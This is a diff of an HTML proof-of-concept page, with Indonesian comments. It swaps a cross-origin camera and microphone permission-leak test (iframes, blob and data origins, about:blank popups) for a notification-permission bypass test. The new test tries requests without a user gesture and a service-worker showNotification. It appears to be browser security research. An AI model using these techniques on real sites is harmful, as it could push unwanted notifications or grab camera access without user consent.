@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Cross-Origin Permission Leak PoC</title>
+<title>Notification Permission Bypass PoC</title>
 <style>
   * { margin:0; padding:0; box-sizing:border-box; }
   body {
@@ -18,55 +18,86 @@
     border-radius: 8px; padding: 14px; margin-bottom: 12px;
   }
   .card h3 { font-size: 0.95em; margin-bottom: 6px; }
+  .card p { color: #8b949e; font-size: 0.8em; margin-bottom: 10px; }
   button {
-    padding: 10px 20px; background: #1f6feb; color: #fff;
-    border: none; border-radius: 6px; font-size: 0.9em;
+    padding: 10px 18px; background: #1f6feb; color: #fff;
+    border: none; border-radius: 6px; font-size: 0.85em;
     cursor: pointer; margin: 4px;
   }
   button:active { opacity: 0.8; }
-  button.red { background: #da3633; }
   .log {
     margin-top: 16px; background: #0d1117; border: 1px solid #30363d;
     border-radius: 8px; padding: 12px; font-family: monospace;
-    font-size: 0.75em; max-height: 250px; overflow-y: auto;
+    font-size: 0.75em; max-height: 300px; overflow-y: auto;
     white-space: pre-wrap; color: #8b949e;
   }
   .ok { color: #2dd4bf; }
   .fail { color: #f87171; }
   .warn { color: #f0ad4e; }
   .info { color: #8b949e; }
-  #preview { max-width: 300px; margin-top: 10px; border-radius: 6px; }
 </style>
 </head>
 <body>
 
-<h1>🔐 Cross-Origin Permission Leak PoC</h1>
-<p class="sub">Test: apakah camera/mic permission dari origin A bocor ke origin B?</p>
+<h1>🔔 Notification Permission Bypass PoC</h1>
+<p class="sub">Test: apakah notification permission bisa diminta/dipakai tanpa user gesture?</p>
 
-<!-- STEP 1 -->
+<!-- TEST 1 -->
 <div class="card">
-  <h3>Step 1 — Grant permission di origin ini</h3>
-  <p class="sub">Klik untuk grant camera access di origin saat ini (localhost)</p>
-  <button onclick="grantHere()">📷 Grant Camera</button>
-  <button onclick="grantMic()">🎤 Grant Mic</button>
-  <video id="preview" autoplay playsinline muted></video>
+  <h3>Test 1 — requestPermission tanpa gesture</h3>
+  <p>Langsung panggil Notification.requestPermission() saat page load</p>
+  <span id="t1-status">⏳ Running on load...</span>
 </div>
 
-<!-- STEP 2 -->
+<!-- TEST 2 -->
 <div class="card">
-  <h3>Step 2 — Query permission dari cross-origin iframe</h3>
-  <p class="sub">Iframe dari origin berbeda mencoba akses camera/mic tanpa prompt</p>
-  <button onclick="testBlobOrigin()">Test blob: origin</button>
-  <button onclick="testDataOrigin()">Test data: origin</button>
-  <button onclick="testSandboxed()">Test sandboxed iframe</button>
-  <button class="red" onclick="testCrossOrigin()">Test cross-origin</button>
+  <h3>Test 2 — requestPermission via setTimeout</h3>
+  <p>Panggil setelah delay (bukan dari event handler)</p>
+  <span id="t2-status">⏳ Waiting 2s...</span>
 </div>
 
-<!-- STEP 3 -->
+<!-- TEST 3 -->
 <div class="card">
-  <h3>Step 3 — Post-navigation permission persistence</h3>
-  <p class="sub">Navigasi ke origin lain, lalu cek apakah permission masih aktif</p>
-  <button onclick="testNavigation()">Test navigation leak</button>
+  <h3>Test 3 — requestPermission via visibilitychange</h3>
+  <p>Trigger saat tab kembali visible (bukan real gesture)</p>
+  <span id="t3-status">⏳ Switch tab lalu kembali</span>
+</div>
+
+<!-- TEST 4 -->
+<div class="card">
+  <h3>Test 4 — requestPermission via focus event</h3>
+  <p>Trigger saat window mendapat focus</p>
+  <span id="t4-status">⏳ Klik di luar lalu kembali</span>
+</div>
+
+<!-- TEST 5 -->
+<div class="card">
+  <h3>Test 5 — new Notification() langsung (skip prompt)</h3>
+  <p>Buat notification object tanpa requestPermission dulu</p>
+  <span id="t5-status">⏳ Running on load...</span>
+</div>
+
+<!-- TEST 6 -->
+<div class="card">
+  <h3>Test 6 — ServiceWorker showNotification tanpa grant</h3>
+  <p>Coba push notification via SW tanpa permission granted</p>
+  <span id="t6-status">⏳ Running on load...</span>
+</div>
+
+<!-- TEST 7 -->
+<div class="card">
+  <h3>Test 7 — Permission re-request setelah deny</h3>
+  <p>Kalau sudah denied, bisa minta ulang tanpa gesture?</p>
+  <button onclick="testReRequest()">Test re-request</button>
+  <span id="t7-status"></span>
+</div>
+
+<!-- BASELINE -->
+<div class="card">
+  <h3>Baseline — requestPermission dengan gesture</h3>
+  <p>Kontrol: panggil dari click handler (normal flow)</p>
+  <button onclick="testBaseline()">🔔 Request with gesture</button>
+  <span id="baseline-status"></span>
 </div>
 
 <div class="log" id="log"></div>
@@ -76,7 +107,6 @@
   'use strict';
 
   var logEl = document.getElementById('log');
-  var currentStream = null;
 
   function log(msg, cls) {
     var ts = new Date().toLocaleTimeString();
@@ -84,196 +114,221 @@
     d.className = cls || 'info';
     d.textContent = '[' + ts + '] ' + msg;
     logEl.prepend(d);
+    console.log('[' + ts + '] ' + msg);
   }
 
-  // ── Step 1: Grant camera/mic di origin ini ──
-  window.grantHere = function () {
-    log('Requesting camera on current origin: ' + location.origin, 'info');
-    navigator.mediaDevices.getUserMedia({ video: true })
-      .then(function (stream) {
-        currentStream = stream;
-        document.getElementById('preview').srcObject = stream;
-        log('✓ Camera GRANTED on ' + location.origin, 'ok');
-        queryPermission('camera');
-      })
-      .catch(function (e) {
-        log('✗ Camera denied: ' + e.message, 'fail');
-      });
-  };
-
-  window.grantMic = function () {
-    log('Requesting mic on current origin: ' + location.origin, 'info');
-    navigator.mediaDevices.getUserMedia({ audio: true })
-      .then(function (stream) {
-        log('✓ Mic GRANTED on ' + location.origin, 'ok');
-        queryPermission('microphone');
-      })
-      .catch(function (e) {
-        log('✗ Mic denied: ' + e.message, 'fail');
-      });
-  };
-
-  function queryPermission(name) {
-    if (navigator.permissions && navigator.permissions.query) {
-      navigator.permissions.query({ name: name }).then(function (p) {
-        log('Permission [' + name + '] state: ' + p.state, p.state === 'granted' ? 'ok' : 'info');
-      }).catch(function () {});
+  function setStatus(id, text, cls) {
+    var el = document.getElementById(id);
+    if (el) {
+      el.textContent = text;
+      el.style.color = cls === 'ok' ? '#2dd4bf' : cls === 'fail' ? '#f87171' : '#f0ad4e';
     }
   }
 
-  // ── Step 2: Cross-origin iframe tests ──
-
-  // Test via blob: URL (null origin)
-  window.testBlobOrigin = function () {
-    log('── Testing blob: origin (null origin) ──', 'warn');
-    var code = iframeTestCode('blob (null origin)');
-    var blob = new Blob([code], { type: 'text/html' });
-    var url = URL.createObjectURL(blob);
-    injectIframe(url, 'blob-frame');
-  };
-
-  // Test via data: URL (null origin)
-  window.testDataOrigin = function () {
-    log('── Testing data: origin (null origin) ──', 'warn');
-    var code = iframeTestCode('data (null origin)');
-    injectIframe('data:text/html;charset=utf-8,' + encodeURIComponent(code), 'data-frame');
-  };
-
-  // Test via sandboxed iframe (same origin but sandboxed)
-  window.testSandboxed = function () {
-    log('── Testing sandboxed iframe ──', 'warn');
-    var code = iframeTestCode('sandboxed iframe');
-    var blob = new Blob([code], { type: 'text/html' });
-    var url = URL.createObjectURL(blob);
-    injectIframe(url, 'sandbox-frame', true);
-  };
-
-  // Test cross-origin (requires second localhost port)
-  window.testCrossOrigin = function () {
-    var port = location.port === '8080' ? '8081' : '8080';
-    var crossUrl = location.protocol + '//localhost:' + port + '/cross-origin-probe.html';
-    log('── Testing cross-origin: localhost:' + port + ' ──', 'warn');
-    log('Pastikan server kedua jalan di port ' + port, 'info');
-    injectIframe(crossUrl, 'cross-frame');
-  };
-
-  function iframeTestCode(label) {
-    return '<!DOCTYPE html><html><body><script>' +
-      'var label = "' + label + '";' +
-      'function report(msg) { parent.postMessage({poc: "perm-leak", msg: msg}, "*"); }' +
-      'report("Iframe [" + label + "] loaded, origin: " + (location.origin || "null"));' +
-      // Query permission state
-      'if (navigator.permissions && navigator.permissions.query) {' +
-      '  navigator.permissions.query({name: "camera"}).then(function(p) {' +
-      '    report("Permission query [camera] in " + label + ": " + p.state);' +
-      '    if (p.state === "granted") report("⚠ LEAK: camera permission visible from " + label);' +
-      '  }).catch(function(e) { report("Permission query blocked in " + label + ": " + e.message); });' +
-      '}' +
-      // Try getUserMedia
-      'if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {' +
-      '  navigator.mediaDevices.getUserMedia({video: true}).then(function(s) {' +
-      '    report("⚠ BYPASS: Camera stream obtained in " + label + " WITHOUT prompt!");' +
-      '    s.getTracks().forEach(function(t) { t.stop(); });' +
-      '  }).catch(function(e) {' +
-      '    report("getUserMedia blocked in " + label + ": " + e.name);' +
-      '  });' +
-      '}' +
-      '<\/script></body></html>';
-  }
-
-  function injectIframe(url, id, sandbox) {
-    var old = document.getElementById(id);
-    if (old) old.remove();
-
-    var f = document.createElement('iframe');
-    f.id = id;
-    f.style.cssText = 'width:0;height:0;border:0;position:absolute;';
-    f.src = url;
-
-    if (sandbox) {
-      f.sandbox = 'allow-scripts';
+  function checkResult(testId, label, result) {
+    if (result === 'granted') {
+      log('⚠ BYPASS [' + label + ']: Permission granted tanpa gesture!', 'ok');
+      setStatus(testId, '⚠ BYPASSED — granted tanpa gesture', 'ok');
+    } else if (result === 'denied') {
+      log('[' + label + ']: Denied (correct)', 'fail');
+      setStatus(testId, '✗ Denied (correct behavior)', 'fail');
+    } else if (result === 'default') {
+      log('[' + label + ']: Dismissed/default', 'info');
+      setStatus(testId, '— Default/dismissed', 'warn');
+    } else {
+      log('[' + label + ']: ' + result, 'info');
+      setStatus(testId, result, 'fail');
     }
-
-    document.body.appendChild(f);
-
-    setTimeout(function () {
-      if (!document.getElementById(id)) return;
-      log('Iframe [' + id + '] test complete (timeout)', 'info');
-    }, 5000);
   }
 
-  // Listen for iframe results
-  window.addEventListener('message', function (e) {
-    if (e.data && e.data.poc === 'perm-leak') {
-      var msg = e.data.msg;
-      var cls = 'info';
-      if (msg.indexOf('BYPASS') !== -1 || msg.indexOf('LEAK') !== -1) cls = 'ok';
-      else if (msg.indexOf('blocked') !== -1 || msg.indexOf('denied') !== -1) cls = 'fail';
-      log(msg, cls);
+  // ── Current state ──
+  log('=== Notification Permission Bypass PoC ===', 'info');
+  log('Origin: ' + location.origin, 'info');
+  log('UA: ' + navigator.userAgent, 'info');
+  log('Current permission: ' + (window.Notification ? Notification.permission : 'N/A'), 'info');
+  log('', 'info');
+
+  if (!window.Notification) {
+    log('Notification API not supported', 'fail');
+    return;
+  }
+
+  // ── TEST 1: requestPermission langsung (no gesture) ──
+  try {
+    var p1 = Notification.requestPermission();
+    if (p1 && p1.then) {
+      p1.then(function (r) { checkResult('t1-status', 'Test 1 (no gesture)', r); })
+        .catch(function (e) {
+          log('[Test 1]: Blocked — ' + e.message, 'fail');
+          setStatus('t1-status', '✗ Blocked: ' + e.message, 'fail');
+        });
+    }
+  } catch (e) {
+    log('[Test 1]: Exception — ' + e.message, 'fail');
+    setStatus('t1-status', '✗ Exception: ' + e.message, 'fail');
+  }
+
+  // ── TEST 2: requestPermission via setTimeout ──
+  setTimeout(function () {
+    try {
+      var p2 = Notification.requestPermission();
+      if (p2 && p2.then) {
+        p2.then(function (r) { checkResult('t2-status', 'Test 2 (setTimeout)', r); })
+          .catch(function (e) {
+            log('[Test 2]: Blocked — ' + e.message, 'fail');
+            setStatus('t2-status', '✗ Blocked: ' + e.message, 'fail');
+          });
+      }
+    } catch (e) {
+      log('[Test 2]: Exception — ' + e.message, 'fail');
+      setStatus('t2-status', '✗ Exception: ' + e.message, 'fail');
+    }
+  }, 2000);
+
+  // ── TEST 3: requestPermission via visibilitychange ──
+  var t3Done = false;
+  document.addEventListener('visibilitychange', function () {
+    if (t3Done || document.hidden) return;
+    t3Done = true;
+    try {
+      var p3 = Notification.requestPermission();
+      if (p3 && p3.then) {
+        p3.then(function (r) { checkResult('t3-status', 'Test 3 (visibilitychange)', r); })
+          .catch(function (e) {
+            log('[Test 3]: Blocked — ' + e.message, 'fail');
+            setStatus('t3-status', '✗ Blocked: ' + e.message, 'fail');
+          });
+      }
+    } catch (e) {
+      setStatus('t3-status', '✗ Exception: ' + e.message, 'fail');
     }
   });
 
-  // ── Step 3: Navigation persistence test ──
-  window.testNavigation = function () {
-    log('── Testing post-navigation permission persistence ──', 'warn');
-
-    // Store flag before navigating
-    sessionStorage.setItem('perm-test', 'pending');
-
-    // Check if we returned from navigation
-    if (sessionStorage.getItem('perm-result')) {
-      log('Previous result: ' + sessionStorage.getItem('perm-result'), 'ok');
-      sessionStorage.removeItem('perm-result');
-      return;
-    }
-
-    log('Will query permission state after navigating to about:blank and back', 'info');
-    log('Opening test in new window...', 'info');
-
-    var w = window.open('about:blank');
-    if (!w) {
-      log('Popup blocked — try allowing popups', 'fail');
-      return;
-    }
-
-    setTimeout(function () {
-      try {
-        w.document.write(
-          '<script>' +
-          'if (navigator.permissions) {' +
-          '  navigator.permissions.query({name:"camera"}).then(function(p) {' +
-          '    opener.postMessage({poc:"perm-leak", msg:"about:blank camera state: " + p.state}, "*");' +
-          '    if (p.state === "granted") opener.postMessage({poc:"perm-leak", msg:"⚠ LEAK: permission persisted on about:blank!"}, "*");' +
-          '  }).catch(function(e) {' +
-          '    opener.postMessage({poc:"perm-leak", msg:"about:blank query blocked: " + e.message}, "*");' +
-          '  });' +
-          '}' +
-          'if (navigator.mediaDevices) {' +
-          '  navigator.mediaDevices.getUserMedia({video:true}).then(function(s) {' +
-          '    opener.postMessage({poc:"perm-leak", msg:"⚠ BYPASS: camera obtained on about:blank!"}, "*");' +
-          '    s.getTracks().forEach(function(t){t.stop();});' +
-          '  }).catch(function(e) {' +
-          '    opener.postMessage({poc:"perm-leak", msg:"about:blank getUserMedia: " + e.name}, "*");' +
-          '  });' +
-          '}' +
-          'setTimeout(function(){close();}, 3000);' +
-          '<\/script>'
-        );
-        w.document.close();
-      } catch (e) {
-        log('Cross-origin write blocked: ' + e.message, 'fail');
+  // ── TEST 4: requestPermission via focus ──
+  var t4Done = false;
+  window.addEventListener('focus', function () {
+    if (t4Done) return;
+    t4Done = true;
+    try {
+      var p4 = Notification.requestPermission();
+      if (p4 && p4.then) {
+        p4.then(function (r) { checkResult('t4-status', 'Test 4 (focus)', r); })
+          .catch(function (e) {
+            log('[Test 4]: Blocked — ' + e.message, 'fail');
+            setStatus('t4-status', '✗ Blocked: ' + e.message, 'fail');
+          });
       }
-    }, 500);
+    } catch (e) {
+      setStatus('t4-status', '✗ Exception: ' + e.message, 'fail');
+    }
+  });
+
+  // ── TEST 5: new Notification() langsung ──
+  try {
+    var n = new Notification('PoC Test', { body: 'Permission bypass test', silent: true });
+    n.onshow = function () {
+      log('⚠ BYPASS [Test 5]: Notification shown tanpa requestPermission!', 'ok');
+      setStatus('t5-status', '⚠ BYPASSED — notification muncul!', 'ok');
+      n.close();
+    };
+    n.onerror = function () {
+      log('[Test 5]: Notification blocked (correct)', 'fail');
+      setStatus('t5-status', '✗ Blocked (correct behavior)', 'fail');
+    };
+    // Fallback check
+    setTimeout(function () {
+      var el = document.getElementById('t5-status');
+      if (el && el.textContent.indexOf('Running') !== -1) {
+        setStatus('t5-status', '✗ No notification shown', 'fail');
+      }
+    }, 3000);
+  } catch (e) {
+    log('[Test 5]: Exception — ' + e.message, 'fail');
+    setStatus('t5-status', '✗ Exception: ' + e.message, 'fail');
+  }
+
+  // ── TEST 6: ServiceWorker showNotification ──
+  (function () {
+    if (!('serviceWorker' in navigator)) {
+      log('[Test 6]: ServiceWorker not available', 'fail');
+      setStatus('t6-status', '✗ SW not available', 'fail');
+      return;
+    }
+    navigator.serviceWorker.getRegistration().then(function (reg) {
+      if (!reg) {
+        // Register minimal SW
+        var swCode = 'self.addEventListener("install", function(e) { self.skipWaiting(); });';
+        var blob = new Blob([swCode], { type: 'application/javascript' });
+        var swUrl = URL.createObjectURL(blob);
+        return navigator.serviceWorker.register(swUrl).then(function (r) {
+          return r;
+        }).catch(function (e) {
+          log('[Test 6]: SW register failed — ' + e.message, 'fail');
+          setStatus('t6-status', '✗ SW register failed', 'fail');
+        });
+      }
+      return reg;
+    }).then(function (reg) {
+      if (!reg) return;
+      setTimeout(function () {
+        try {
+          reg.showNotification('PoC Test SW', { body: 'SW notification bypass test', silent: true })
+            .then(function () {
+              log('⚠ BYPASS [Test 6]: SW notification shown tanpa permission!', 'ok');
+              setStatus('t6-status', '⚠ BYPASSED — SW notification muncul!', 'ok');
+            })
+            .catch(function (e) {
+              log('[Test 6]: SW showNotification blocked — ' + e.message, 'fail');
+              setStatus('t6-status', '✗ Blocked: ' + e.message, 'fail');
+            });
+        } catch (e) {
+          log('[Test 6]: Exception — ' + e.message, 'fail');
+          setStatus('t6-status', '✗ Exception: ' + e.message, 'fail');
+        }
+      }, 1000);
+    });
+  })();
+
+  // ── TEST 7: Re-request after deny ──
+  window.testReRequest = function () {
+    log('Current state: ' + Notification.permission, 'info');
+    if (Notification.permission !== 'denied') {
+      log('[Test 7]: Permission belum denied — deny dulu via baseline', 'warn');
+      setStatus('t7-status', '— Deny permission dulu lewat baseline', 'warn');
+      return;
+    }
+    try {
+      var p7 = Notification.requestPermission();
+      if (p7 && p7.then) {
+        p7.then(function (r) {
+          if (r === 'granted') {
+            log('⚠ BYPASS [Test 7]: Re-granted setelah denied!', 'ok');
+            setStatus('t7-status', '⚠ BYPASSED — re-granted!', 'ok');
+          } else if (r === 'default') {
+            log('⚠ PARTIAL [Test 7]: State reset ke default setelah deny', 'warn');
+            setStatus('t7-status', '⚠ Partial — state reset ke default', 'warn');
+          } else {
+            log('[Test 7]: Still denied (correct)', 'fail');
+            setStatus('t7-status', '✗ Still denied (correct)', 'fail');
+          }
+        }).catch(function (e) {
+          log('[Test 7]: Blocked — ' + e.message, 'fail');
+          setStatus('t7-status', '✗ Blocked', 'fail');
+        });
+      }
+    } catch (e) {
+      setStatus('t7-status', '✗ Exception', 'fail');
+    }
   };
 
-  // ── Init ──
-  log('=== Cross-Origin Permission Leak PoC ===', 'info');
-  log('Origin: ' + location.origin, 'info');
-  log('UA: ' + navigator.userAgent, 'info');
-  log('', 'info');
-  log('Step 1: Grant camera/mic di origin ini', 'info');
-  log('Step 2: Cek apakah permission bocor ke origin lain', 'info');
-  log('Step 3: Cek apakah permission persist setelah navigasi', 'info');
+  // ── BASELINE: with gesture ──
+  window.testBaseline = function () {
+    log('Baseline: requesting with user gesture...', 'info');
+    Notification.requestPermission().then(function (r) {
+      log('Baseline result: ' + r, r === 'granted' ? 'ok' : 'fail');
+      setStatus('baseline-status', 'Result: ' + r, r === 'granted' ? 'ok' : 'fail');
+    });
+  };
 })();
 </script>
 </body>
